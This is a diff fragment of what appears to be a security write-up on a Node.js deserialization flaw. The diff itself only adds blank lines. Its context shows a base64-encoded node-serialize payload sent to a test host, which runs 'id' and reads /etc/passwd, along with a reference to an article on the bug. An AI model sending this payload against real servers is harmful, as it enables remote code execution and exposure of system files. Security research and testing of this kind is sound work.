@@ -30,6 +30,8 @@ Referer: http://target.local/passphrasegen.html
 {"data":"eyJyY2UiOiJfJCRORF9GVU5DJCRfZnVuY3Rpb24gKCl7cmVxdWlyZSgnY2hpbGRfcHJvY2VzcycpLmV4ZWMoJ2lkO2NhdCAvZXRjL3Bhc3N3ZCcsIGZ1bmN0aW9uKGVycm9yLCBzdGRvdXQsIHN0ZGVycikgeyBjb25zb2xlLmxvZyhzdGRvdXQpIH0pO30oKSJ9"}
 ```
 
+
+
 ### References
 
 * https://opsecx.com/index.php/2017/02/08/exploiting-node-js-deserialization-bug-for-remote-code-execution/
